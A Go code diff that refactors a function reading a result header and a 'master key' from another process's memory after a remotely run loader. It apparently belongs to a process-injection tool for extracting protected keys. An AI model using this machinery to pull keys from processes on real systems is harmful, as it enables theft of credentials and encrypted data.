@@ -287,38 +287,26 @@ func runAndWait(proc windows.Handle, remoteBase uintptr, loaderRVA uint32, param
 
 // readScratch errs only when our own read fails; a failure the payload reports comes back in the result.
 func readScratch(proc windows.Handle, remoteBase uintptr) (scratchResult, error) {
-	// hdr is offsets 0x28..0x33: marker, status, err code, reserved, then hresult and com_err as LE u32.
-	var hdr [12]byte
+	buf := make([]byte, bootstrap.KeyOffset+bootstrap.KeyLen)
 	var n uintptr
-	if err := windows.ReadProcessMemory(proc,
-		remoteBase+uintptr(bootstrap.MarkerOffset),
-		&hdr[0], uintptr(len(hdr)), &n); err != nil {
-		return scratchResult{}, fmt.Errorf("read scratch header: %w", err)
+	if err := windows.ReadProcessMemory(proc, remoteBase, &buf[0], uintptr(len(buf)), &n); err != nil {
+		return scratchResult{}, fmt.Errorf("read scratch: %w", err)
 	}
-	if int(n) != len(hdr) {
-		return scratchResult{}, fmt.Errorf("read scratch header: short read %d/%d", n, len(hdr))
+	if int(n) != len(buf) {
+		return scratchResult{}, fmt.Errorf("read scratch: short read %d/%d", n, len(buf))
 	}
 	result := scratchResult{
-		Marker:  hdr[0],
-		Status:  hdr[1],
-		ErrCode: hdr[2],
-		HResult: binary.LittleEndian.Uint32(hdr[4:8]),
-		ComErr:  binary.LittleEndian.Uint32(hdr[8:12]),
+		Marker:  buf[bootstrap.MarkerOffset],
+		Status:  buf[bootstrap.KeyStatusOffset],
+		ErrCode: buf[bootstrap.ExtractErrCodeOffset],
+		HResult: binary.LittleEndian.Uint32(buf[bootstrap.HResultOffset:]),
+		ComErr:  binary.LittleEndian.Uint32(buf[bootstrap.ComErrOffset:]),
 	}
-	if result.Status != bootstrap.KeyStatusReady {
-		return result, nil
+	if result.Status == bootstrap.KeyStatusReady {
+		key := make([]byte, bootstrap.KeyLen)
+		copy(key, buf[bootstrap.KeyOffset:])
+		result.Key = key
 	}
-
-	buf := make([]byte, bootstrap.KeyLen)
-	if err := windows.ReadProcessMemory(proc,
-		remoteBase+uintptr(bootstrap.KeyOffset),
-		&buf[0], uintptr(bootstrap.KeyLen), &n); err != nil {
-		return result, fmt.Errorf("read master key from scratch: %w", err)
-	}
-	if int(n) != bootstrap.KeyLen {
-		return result, fmt.Errorf("read master key from scratch: short read %d/%d", n, bootstrap.KeyLen)
-	}
-	result.Key = buf
 	return result, nil
 }
 
